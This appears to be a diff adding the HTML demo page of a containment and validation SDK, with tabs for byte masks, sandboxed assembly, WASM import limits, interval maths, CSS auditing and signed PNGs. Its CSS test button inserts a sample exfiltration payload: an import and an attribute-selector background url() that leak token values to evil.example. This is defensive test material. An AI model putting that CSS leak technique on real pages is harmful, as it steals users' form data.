@@ -1,0 +1,553 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Boundary Box SDK v1.0.0 — Multi-Layer Containment &amp; Immutable Media Workbench</title>
+  <link rel="icon" type="image/svg+xml" href="./icon.svg" />
+  <style>
+    :root {
+      --bg: #070c15;
+      --panel: #0f172a;
+      --alt: #0b1220;
+      --border: #1e293b;
+      --text: #e2e8f0;
+      --muted: #94a3b8;
+      --accent: #38bdf8;
+      --green: #22c55e;
+      --red: #ef4444;
+      --mono: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace;
+      --sans: system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    }
+    * { box-sizing: border-box; }
+    body { margin: 0; padding: 18px; background: var(--bg); color: var(--text); font-family: var(--sans); line-height: 1.45; }
+    .container { max-width: 1340px; margin: 0 auto; display: grid; gap: 14px; }
+    header, section { background: var(--panel); border: 1px solid var(--border); border-radius: 12px; padding: 14px 16px; }
+    header { display: flex; flex-wrap: wrap; justify-content: space-between; align-items: center; gap: 12px; }
+    h1 { margin: 0; font-size: 1.2rem; color: var(--accent); }
+    .sub { color: var(--muted); font-size: 0.83rem; margin-top: 3px; }
+    .pill { padding: 4px 10px; border-radius: 999px; font-family: var(--mono); font-size: 0.78rem; border: 1px solid var(--border); background: var(--alt); }
+    .pill.ok { border-color: rgba(34,197,94,0.45); color: #86efac; background: rgba(34,197,94,0.12); }
+    .pill.bad { border-color: rgba(239,68,68,0.45); color: #fca5a5; background: rgba(239,68,68,0.12); }
+    .tabs { display: flex; flex-wrap: wrap; gap: 8px; }
+    .tab-btn {
+      background: var(--alt); color: var(--muted); border: 1px solid var(--border);
+      border-radius: 8px; padding: 8px 12px; cursor: pointer; font-weight: 600; font-size: 0.84rem;
+    }
+    .tab-btn.active { background: #0369a1; border-color: #38bdf8; color: #fff; }
+    .top-layout { display: grid; grid-template-columns: 1.35fr 0.65fr; gap: 14px; align-items: start; }
+    @media (max-width: 1020px) { .top-layout { grid-template-columns: 1fr; } }
+    .panel-box { display: none; flex-direction: column; gap: 10px; }
+    .panel-box.active { display: flex; }
+    .controls { display: flex; flex-wrap: wrap; gap: 8px; align-items: center; }
+    label { font-size: 0.8rem; color: var(--muted); display: inline-flex; align-items: center; gap: 6px; }
+    input, select, button {
+      background: var(--alt); color: var(--text); border: 1px solid var(--border);
+      border-radius: 8px; padding: 7px 10px; font-size: 0.84rem;
+    }
+    button { cursor: pointer; font-weight: 600; }
+    button:hover { border-color: var(--accent); }
+    button.primary { background: #0369a1; border-color: #0284c7; color: #fff; }
+    button.good { background: #15803d; border-color: #16a34a; color: #fff; }
+    button.danger { background: #991b1b; border-color: #dc2626; color: #fff; }
+    textarea {
+      width: 100%; min-height: 120px; background: #050911; color: #dbeafe;
+      border: 1px solid var(--border); border-radius: 8px; padding: 10px;
+      font-family: var(--mono); font-size: 0.82rem; resize: vertical;
+    }
+    pre {
+      margin: 0; background: #050911; border: 1px solid var(--border); border-radius: 8px;
+      padding: 10px; font-family: var(--mono); font-size: 0.77rem; overflow: auto; max-height: 210px;
+      white-space: pre-wrap; word-break: break-word;
+    }
+    .bitmap-grid {
+      display: grid; grid-template-columns: repeat(16, minmax(0, 1fr)); gap: 3px;
+      font-family: var(--mono); font-size: 0.68rem;
+    }
+    .bit-cell {
+      text-align: center; padding: 4px 2px; border-radius: 4px; border: 1px solid var(--border);
+      cursor: pointer; user-select: none; background: #1e293b; color: #94a3b8;
+    }
+    .bit-cell.on { background: rgba(34,197,94,0.22); border-color: #22c55e; color: #86efac; font-weight: 700; }
+    canvas#boxCanvas {
+      width: 100%; height: auto; display: block; background: #040811;
+      border: 1px solid var(--border); border-radius: 10px;
+    }
+    .media-row { display: flex; flex-wrap: wrap; gap: 14px; align-items: center; }
+    .media-preview {
+      width: 160px; height: 160px; border: 1px solid var(--border); border-radius: 8px;
+      image-rendering: pixelated; background: #050911; object-fit: contain;
+    }
+    footer { text-align: center; color: var(--muted); font-size: 0.78rem; }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <header>
+      <div>
+        <h1>Boundary Box SDK v1.0.0 — Containment as Intrinsic Geometry</h1>
+        <div class="sub">B = (D, M, C, E, H) · Bytes · Opcodes/ASM · Real LEB128 WASM · Intervals/Structs · CSS · Immutable PNG (bbOx + Ed25519)</div>
+      </div>
+      <div class="controls">
+        <span id="globalStatusBadge" class="pill ok">BOUNDARY VERIFIED</span>
+      </div>
+    </header>
+
+    <section class="tabs" role="tablist">
+      <button class="tab-btn active" data-tab="byte">1. Byte &amp; Char (0x00..0xFF)</button>
+      <button class="tab-btn" data-tab="asm">2. Opcode &amp; ASM Box</button>
+      <button class="tab-btn" data-tab="wasm">3. WASM Binary Box</button>
+      <button class="tab-btn" data-tab="interval">4. Interval &amp; Struct Box</button>
+      <button class="tab-btn" data-tab="css">5. CSS Containment Box</button>
+      <button class="tab-btn" data-tab="media">6. Immutable Media Box (PNG + bbOx)</button>
+    </section>
+
+    <div class="top-layout">
+      <section>
+        <!-- TAB 1: BYTE & CHAR -->
+        <div id="tab-byte" class="panel-box active">
+          <div class="controls">
+            <button id="btnBytePresetAscii" class="primary">Load ASCII_PRINTABLE</button>
+            <button id="btnBytePresetHex">Load HEX_BYTES</button>
+            <button id="btnAuditText" class="good">Audit Text &amp; Stego</button>
+            <button id="btnInjectStego" class="danger">Inject Zero-Width + Bidi (BLOCK)</button>
+          </div>
+          <label>Input String to Test Against 256-Bit Byte Mask + Unicode Interval Box:</label>
+          <input id="byteTestText" type="text" value="DeadBeef09_SAFE" />
+          <div class="sub">Interactive 16×16 (`0x00..0xFF`) Byte Bitmap (click any byte to toggle):</div>
+          <div id="byteGrid" class="bitmap-grid"></div>
+          <pre id="byteOutput"></pre>
+        </div>
+
+        <!-- TAB 2: OPCODE & ASM -->
+        <div id="tab-asm" class="panel-box">
+          <div class="controls">
+            <label>Capability Policy:
+              <select id="asmPolicySelect">
+                <option value="PURE_MATH_BOX">PURE_MATH_BOX (no memory/IO)</option>
+                <option value="MEMORY_SANDBOX_BOX">MEMORY_SANDBOX_BOX</option>
+                <option value="FULL_BOX">FULL_BOX</option>
+              </select>
+            </label>
+            <button id="btnAsmRun" class="good">Static Verify &amp; Execute</button>
+            <button id="btnAsmBlockTest" class="danger">Test M_STORE in PURE_MATH_BOX (BLOCK)</button>
+          </div>
+          <textarea id="asmSource">PUSH 6
+STORE 0
+LOAD 0
+PUSH 7
+MUL
+HALT</textarea>
+          <pre id="asmOutput"></pre>
+        </div>
+
+        <!-- TAB 3: WASM BINARY -->
+        <div id="tab-wasm" class="panel-box">
+          <div class="controls">
+            <label>Expr f(x, y): <input id="wasmExprInput" type="text" value="sqrt(x * x + y * y)" style="min-width: 210px;" /></label>
+            <label>x: <input id="wasmX" type="number" value="3" style="width: 70px;" /></label>
+            <label>y: <input id="wasmY" type="number" value="4" style="width: 70px;" /></label>
+          </div>
+          <div class="controls">
+            <button id="btnWasmCompileRun" class="good">Compile LEB128 .wasm + Verify + Run</button>
+            <button id="btnWasmBlockImport" class="danger">Test Forbidden Import (BLOCK)</button>
+            <button id="btnWasmDownload">Download .wasm</button>
+          </div>
+          <pre id="wasmOutput"></pre>
+        </div>
+
+        <!-- TAB 4: INTERVAL & STRUCT -->
+        <div id="tab-interval" class="panel-box">
+          <div class="controls">
+            <label>Expr: <input id="ivExprInput" type="text" value="(x * y) + sqrt(x)" style="min-width: 190px;" /></label>
+            <label>x ∈ [<input id="ivXLo" type="number" value="1" style="width:60px;" />, <input id="ivXHi" type="number" value="9" style="width:60px;" />]</label>
+            <label>y ∈ [<input id="ivYLo" type="number" value="2" style="width:60px;" />, <input id="ivYHi" type="number" value="5" style="width:60px;" />]</label>
+          </div>
+          <div class="controls">
+            <button id="btnIvEval" class="good">Compute Output Box + FramedStruct</button>
+            <button id="btnIvDivZero" class="danger">Test Div-by-Zero Interval (BLOCK)</button>
+          </div>
+          <pre id="intervalOutput"></pre>
+        </div>
+
+        <!-- TAB 5: CSS BOX -->
+        <div id="tab-css" class="panel-box">
+          <div class="controls">
+            <button id="btnCssAudit" class="good">Audit CSS Box</button>
+            <button id="btnCssExfilTest" class="danger">Test Exfil url() &amp; [attr^=] (BLOCK)</button>
+          </div>
+          <textarea id="cssInput">.widget-box {
+  contain: layout style paint;
+  position: relative;
+  z-index: 10;
+  color: #38bdf8;
+}</textarea>
+          <pre id="cssOutput"></pre>
+        </div>
+
+        <!-- TAB 6: IMMUTABLE MEDIA BOX -->
+        <div id="tab-media" class="panel-box">
+          <div class="controls">
+            <button id="btnMediaMint" class="good">Mint Signed PNG (bbOx + Ed25519)</button>
+            <button id="btnMediaVerify" class="primary">Verify Active PNG</button>
+            <button id="btnMediaChild">Derive Child PNG (Link Parent Digest)</button>
+            <button id="btnMediaTamper" class="danger">Flip 1 Pixel Byte (Tamper BLOCK)</button>
+            <button id="btnMediaDownload">Download .png</button>
+          </div>
+          <div class="media-row">
+            <img id="mediaPreview" class="media-preview" alt="Immutable PNG Media Boundary Box preview" />
+            <div style="flex: 1; min-width: 240px;">
+              <pre id="mediaOutput" style="max-height: 220px;"></pre>
+            </div>
+          </div>
+        </div>
+      </section>
+
+      <section>
+        <div style="font-weight: 700; font-size: 0.94rem; margin-bottom: 8px;">2D Nested Spatial Box Visualizer</div>
+        <canvas id="boxCanvas" width="460" height="360"></canvas>
+        <div id="canvasCaption" class="sub" style="margin-top: 8px; font-family: var(--mono);"></div>
+      </section>
+    </div>
+
+    <footer>
+      eyeoverthink/boundary-box-sdk v1.0.0 · Apache-2.0 · Zero runtime dependencies · Zero external network calls
+    </footer>
+  </div>
+
+  <script type="module">
+    import {
+      ASCII_PRINTABLE,
+      HEX_BYTES,
+      SAFE_TEXT_NO_STEGO,
+      PURE_MATH_BOX,
+      MEMORY_SANDBOX_BOX,
+      FULL_BOX,
+      assembleBoxed,
+      verifyAsmBox,
+      runBoxedAsm,
+      compileExprToWasm,
+      verifyWasmBox,
+      injectForbiddenImportWasm,
+      instantiateBoxedWasm,
+      evaluateExpressionBox,
+      encodeFramedBox,
+      verifyFramedBox,
+      auditCssBox,
+      generateProceduralPatternRgba,
+      parsePngChunks,
+      createMediaBoundaryBox,
+      verifyMediaBoundaryBox,
+      deriveChildMediaBox,
+    } from "./lib/index.js";
+
+    const globalBadge = document.getElementById("globalStatusBadge");
+    const canvas = document.getElementById("boxCanvas");
+    const ctx = canvas.getContext("2d");
+
+    function drawBoxDiagram(title, ok, outerLabel, innerLabel, statusText) {
+      ctx.fillStyle = "#040811";
+      ctx.fillRect(0, 0, canvas.width, canvas.height);
+
+      // Outer Boundary Box
+      ctx.strokeStyle = ok ? "#38bdf8" : "#ef4444";
+      ctx.lineWidth = 3;
+      ctx.strokeRect(24, 24, canvas.width - 48, canvas.height - 48);
+      ctx.fillStyle = "#94a3b8";
+      ctx.font = "12px monospace";
+      ctx.fillText(outerLabel, 36, 46);
+
+      // Inner Contained Box (breaks border if violated)
+      const innerX = ok ? 64 : 14;
+      const innerY = 74;
+      const innerW = ok ? canvas.width - 128 : canvas.width - 36;
+      const innerH = canvas.height - 138;
+      ctx.fillStyle = ok ? "rgba(34, 197, 94, 0.12)" : "rgba(239, 68, 68, 0.16)";
+      ctx.fillRect(innerX, innerY, innerW, innerH);
+      ctx.strokeStyle = ok ? "#22c55e" : "#ef4444";
+      ctx.lineWidth = 2.5;
+      ctx.strokeRect(innerX, innerY, innerW, innerH);
+
+      ctx.fillStyle = "#f8fafc";
+      ctx.font = "bold 14px sans-serif";
+      ctx.fillText(title, 82, 112);
+      ctx.fillStyle = ok ? "#86efac" : "#fca5a5";
+      ctx.font = "12px monospace";
+      ctx.fillText(innerLabel, 82, 144);
+      ctx.fillText(statusText, 82, 174);
+
+      globalBadge.textContent = ok ? "PASS: CONTAINED" : "BLOCK: ESCAPED BOX";
+      globalBadge.className = `pill ${ok ? "ok" : "bad"}`;
+      document.getElementById("canvasCaption").textContent = statusText;
+    }
+
+    // Tab switching
+    document.querySelectorAll(".tab-btn").forEach((btn) => {
+      btn.addEventListener("click", () => {
+        document.querySelectorAll(".tab-btn").forEach((b) => b.classList.remove("active"));
+        document.querySelectorAll(".panel-box").forEach((p) => p.classList.remove("active"));
+        btn.classList.add("active");
+        document.getElementById(`tab-${btn.dataset.tab}`).classList.add("active");
+      });
+    });
+
+    // --- TAB 1: BYTE & CHAR ---
+    let activeByteBox = ASCII_PRINTABLE.clone("ACTIVE_BYTE_BOX");
+    const byteGrid = document.getElementById("byteGrid");
+    function renderByteGrid() {
+      byteGrid.innerHTML = "";
+      for (let b = 0; b < 256; b++) {
+        const cell = document.createElement("div");
+        cell.className = `bit-cell ${activeByteBox.contains(b) ? "on" : ""}`;
+        cell.textContent = b.toString(16).toUpperCase().padStart(2, "0");
+        cell.addEventListener("click", () => {
+          if (activeByteBox.contains(b)) activeByteBox.denyByte(b);
+          else activeByteBox.allowByte(b);
+          renderByteGrid();
+          runByteAudit();
+        });
+        byteGrid.appendChild(cell);
+      }
+    }
+    function runByteAudit() {
+      const txt = document.getElementById("byteTestText").value;
+      const bAudit = activeByteBox.auditBytes(txt);
+      const uAudit = SAFE_TEXT_NO_STEGO.auditString(txt);
+      const ok = bAudit.ok && uAudit.ok;
+      document.getElementById("byteOutput").textContent = JSON.stringify(
+        {
+          ok,
+          hexMask256Bit: activeByteBox.toHexMask(),
+          allowedBytes: activeByteBox.allowedCount(),
+          byteAudit: bAudit,
+          unicodeAudit: uAudit,
+        },
+        null,
+        2,
+      );
+      drawBoxDiagram(
+        "Layer 1: 256-Bit ByteMask + Unicode Box",
+        ok,
+        `D_byte(${activeByteBox.allowedCount()}/256) ∩ SAFE_TEXT`,
+        ok ? "PASS: All bytes & codepoints contained" : "BLOCK: Stego/disallowed codepoint detected",
+        `violations: bytes=${bAudit.violationCount}, unicode=${uAudit.violationCount}`,
+      );
+    }
+    document.getElementById("btnBytePresetAscii").addEventListener("click", () => {
+      activeByteBox = ASCII_PRINTABLE.clone("ASCII_PRINTABLE");
+      renderByteGrid();
+      runByteAudit();
+    });
+    document.getElementById("btnBytePresetHex").addEventListener("click", () => {
+      activeByteBox = HEX_BYTES.clone("HEX_BYTES");
+      renderByteGrid();
+      runByteAudit();
+    });
+    document.getElementById("btnAuditText").addEventListener("click", runByteAudit);
+    document.getElementById("btnInjectStego").addEventListener("click", () => {
+      document.getElementById("byteTestText").value = "AllowedPrefix\u200B\uFE0F\u202E";
+      runByteAudit();
+    });
+
+    // --- TAB 2: OPCODE & ASM ---
+    function getAsmPolicyBox() {
+      const val = document.getElementById("asmPolicySelect").value;
+      return val === "MEMORY_SANDBOX_BOX" ? MEMORY_SANDBOX_BOX : val === "FULL_BOX" ? FULL_BOX : PURE_MATH_BOX;
+    }
+    function runAsmUI() {
+      try {
+        const box = getAsmPolicyBox();
+        const prog = assembleBoxed(document.getElementById("asmSource").value);
+        const ver = verifyAsmBox(prog, { allowedOpcodes: box });
+        if (!ver.ok) {
+          document.getElementById("asmOutput").textContent = JSON.stringify({ status: "BLOCKED", ver }, null, 2);
+          drawBoxDiagram("Layer 2: ASM Static Box", false, `Capability: ${box.name}`, ver.violations[0].code, ver.violations[0].message);
+          return;
+        }
+        const run = runBoxedAsm(prog, { allowedOpcodes: box });
+        document.getElementById("asmOutput").textContent = JSON.stringify({ status: "PASS", top: run.top, steps: run.steps, stackEnvelope: ver.stackEnvelope, verification: ver }, null, 2);
+        drawBoxDiagram("Layer 2: ASM Static Box", true, `Capability: ${box.name}`, `stackEnvelope=[${ver.stackEnvelope.join(", ")}]`, `PASS: top=${run.top}, steps=${run.steps}`);
+      } catch (err) {
+        document.getElementById("asmOutput").textContent = `ERROR: ${err.message}`;
+        drawBoxDiagram("Layer 2: ASM Static Box", false, "Parser / Runtime Gate", "TRAP", err.message);
+      }
+    }
+    document.getElementById("btnAsmRun").addEventListener("click", runAsmUI);
+    document.getElementById("btnAsmBlockTest").addEventListener("click", () => {
+      document.getElementById("asmPolicySelect").value = "PURE_MATH_BOX";
+      document.getElementById("asmSource").value = "PUSH 99\nPUSH 0\nM_STORE\nHALT";
+      runAsmUI();
+    });
+
+    // --- TAB 3: WASM BINARY ---
+    let lastWasmBytes = null;
+    async function runWasmCompileAndRun() {
+      try {
+        const expr = document.getElementById("wasmExprInput").value;
+        const x = Number(document.getElementById("wasmX").value);
+        const y = Number(document.getElementById("wasmY").value);
+        lastWasmBytes = compileExprToWasm(expr, { memoryPages: 1 });
+        const { verification, exports } = await instantiateBoxedWasm(lastWasmBytes, { maxImports: 0, maxMemoryPages: 1 });
+        const result = exports.eval(x, y);
+        document.getElementById("wasmOutput").textContent = JSON.stringify(
+          {
+            status: "PASS",
+            evalResult: result,
+            wasmBytes: lastWasmBytes.length,
+            imports: verification.info.imports.length,
+            sections: verification.info.sections,
+            boundaryManifest: verification.info.boundaryManifest,
+          },
+          null,
+          2,
+        );
+        drawBoxDiagram("Layer 3: WASM Binary Box", true, "Pre-Instantiation LEB128 Gate", `eval(${x},${y}) = ${result}`, `0 imports, ${lastWasmBytes.length} B .wasm PASS`);
+      } catch (err) {
+        document.getElementById("wasmOutput").textContent = `BLOCKED: ${err.message}`;
+        drawBoxDiagram("Layer 3: WASM Binary Box", false, "Pre-Instantiation LEB128 Gate", "WASM_BOX_REJECTED", err.message);
+      }
+    }
+    document.getElementById("btnWasmCompileRun").addEventListener("click", runWasmCompileAndRun);
+    document.getElementById("btnWasmBlockImport").addEventListener("click", async () => {
+      lastWasmBytes = injectForbiddenImportWasm(document.getElementById("wasmExprInput").value);
+      const ver = verifyWasmBox(lastWasmBytes, { maxImports: 0, maxMemoryPages: 1 });
+      document.getElementById("wasmOutput").textContent = JSON.stringify({ status: "BLOCKED", verification: ver }, null, 2);
+      drawBoxDiagram("Layer 3: WASM Binary Box", false, "maxImports=0 Envelope", ver.violations[0].code, ver.violations[0].message);
+    });
+    document.getElementById("btnWasmDownload").addEventListener("click", () => {
+      if (!lastWasmBytes) return;
+      const url = URL.createObjectURL(new Blob([lastWasmBytes], { type: "application/wasm" }));
+      const a = document.createElement("a");
+      a.href = url; a.download = "boxed-expr.wasm"; a.click();
+      URL.revokeObjectURL(url);
+    });
+
+    // --- TAB 4: INTERVAL & STRUCT ---
+    async function runIntervalUI() {
+      try {
+        const expr = document.getElementById("ivExprInput").value;
+        const xIv = [Number(document.getElementById("ivXLo").value), Number(document.getElementById("ivXHi").value)];
+        const yIv = [Number(document.getElementById("ivYLo").value), Number(document.getElementById("ivYHi").value)];
+        const out = evaluateExpressionBox(expr, { x: xIv, y: yIv });
+        const fbox = await encodeFramedBox({ expr, outLo: out.lo, outHi: out.hi });
+        const fVer = await verifyFramedBox(fbox, (f) => f.outLo <= f.outHi);
+        document.getElementById("intervalOutput").textContent = JSON.stringify(
+          { status: "PASS", outputInterval: [out.lo, out.hi], framedBoxBytes: fbox.length, framedShaCheck: fVer.ok },
+          null,
+          2,
+        );
+        drawBoxDiagram("Layer 4: Interval & FBOX Struct", true, "Codomain Enclosure + SHA-256", `f([x],[y]) ⊆ [${out.lo.toFixed(3)}, ${out.hi.toFixed(3)}]`, `FramedBoxStruct ${fbox.length} B VALID`);
+      } catch (err) {
+        document.getElementById("intervalOutput").textContent = JSON.stringify({ status: "BLOCKED", code: err.code || "ERROR", error: err.message }, null, 2);
+        drawBoxDiagram("Layer 4: Interval & FBOX Struct", false, "Domain Soundness Gate", err.code || "VIOLATION", err.message);
+      }
+    }
+    document.getElementById("btnIvEval").addEventListener("click", runIntervalUI);
+    document.getElementById("btnIvDivZero").addEventListener("click", () => {
+      document.getElementById("ivExprInput").value = "x / y";
+      document.getElementById("ivYLo").value = "-1";
+      document.getElementById("ivYHi").value = "1";
+      runIntervalUI();
+    });
+
+    // --- TAB 5: CSS BOX ---
+    function runCssAuditUI() {
+      const res = auditCssBox(document.getElementById("cssInput").value);
+      document.getElementById("cssOutput").textContent = JSON.stringify({ status: res.ok ? "PASS" : "BLOCKED", ...res }, null, 2);
+      drawBoxDiagram(
+        "Layer 5: CSS Containment Box",
+        res.ok,
+        "contain + URL/Attr Channel Gate",
+        res.ok ? "PASS: Isolated CSS geometry" : `BLOCKED: ${res.violations.length} violation(s)`,
+        res.ok ? "contain verified, 0 exfil channels" : res.violations[0].code,
+      );
+    }
+    document.getElementById("btnCssAudit").addEventListener("click", runCssAuditUI);
+    document.getElementById("btnCssExfilTest").addEventListener("click", () => {
+      document.getElementById("cssInput").value = `@import url('https://evil.example/s.css');\ninput[value^="tok"] { background: url(https://evil.example/leak); z-index: 99999; position: fixed; }`;
+      runCssAuditUI();
+    });
+
+    // --- TAB 6: IMMUTABLE MEDIA BOX ---
+    let activePngBytes = null;
+    let activePreviewUrl = null;
+    function showPngPreview(pngBytes) {
+      if (activePreviewUrl) URL.revokeObjectURL(activePreviewUrl);
+      activePreviewUrl = URL.createObjectURL(new Blob([pngBytes], { type: "image/png" }));
+      document.getElementById("mediaPreview").src = activePreviewUrl;
+    }
+    async function verifyActivePngUI() {
+      if (!activePngBytes) return;
+      const res = await verifyMediaBoundaryBox(activePngBytes);
+      document.getElementById("mediaOutput").textContent = JSON.stringify(
+        {
+          status: res.ok ? "VALID" : "BLOCKED / INVALID",
+          crcValid: res.crcValid,
+          payloadHashMatch: res.payloadHashMatch,
+          signatureValid: res.signatureValid,
+          boxDigest: res.boxDigest,
+          parentBoxDigest: res.manifest?.payload?.parentBoxDigest ?? null,
+          generation: res.manifest?.payload?.metadata?.generation ?? 0,
+          chunks: res.chunks,
+          violations: res.violations,
+        },
+        null,
+        2,
+      );
+      drawBoxDiagram(
+        "Layer 6: Self-Contained Media Box (PNG + bbOx)",
+        res.ok,
+        "IHDR + IDAT + bbOx (Ed25519)",
+        res.ok ? `VALID digest=${(res.boxDigest || "").slice(0, 14)}...` : `INVALID: ${res.violations[0]}`,
+        `crc=${res.crcValid} sha=${res.payloadHashMatch} sig=${res.signatureValid}`,
+      );
+    }
+    async function mintMediaUI() {
+      const box = await createMediaBoundaryBox({
+        width: 64,
+        height: 64,
+        rgba: generateProceduralPatternRgba(64, 64, 42),
+        metadata: { label: "genesis-media-box", generation: 0 },
+      });
+      activePngBytes = box.pngBytes;
+      showPngPreview(activePngBytes);
+      await verifyActivePngUI();
+    }
+    document.getElementById("btnMediaMint").addEventListener("click", mintMediaUI);
+    document.getElementById("btnMediaVerify").addEventListener("click", verifyActivePngUI);
+    document.getElementById("btnMediaChild").addEventListener("click", async () => {
+      if (!activePngBytes) await mintMediaUI();
+      const child = await deriveChildMediaBox(activePngBytes, {
+        width: 64,
+        height: 64,
+        rgba: generateProceduralPatternRgba(64, 64, 137),
+        metadata: { label: "derived-child-media" },
+      });
+      activePngBytes = child.pngBytes;
+      showPngPreview(activePngBytes);
+      await verifyActivePngUI();
+    });
+    document.getElementById("btnMediaTamper").addEventListener("click", async () => {
+      if (!activePngBytes) await mintMediaUI();
+      const parsed = parsePngChunks(activePngBytes);
+      const idat = parsed.chunks.find((c) => c.type === "IDAT");
+      const mutated = new Uint8Array(activePngBytes);
+      mutated[idat.offset + 25] ^= 0xff;
+      activePngBytes = mutated;
+      await verifyActivePngUI();
+    });
+    document.getElementById("btnMediaDownload").addEventListener("click", () => {
+      if (!activePngBytes) return;
+      const url = URL.createObjectURL(new Blob([activePngBytes], { type: "image/png" }));
+      const a = document.createElement("a");
+      a.href = url; a.download = "immutable-media-box.png"; a.click();
+      URL.revokeObjectURL(url);
+    });
+
+    // Initial render
+    renderByteGrid();
+    runByteAudit();
+    mintMediaUI();
+  </script>
+</body>
+</html>
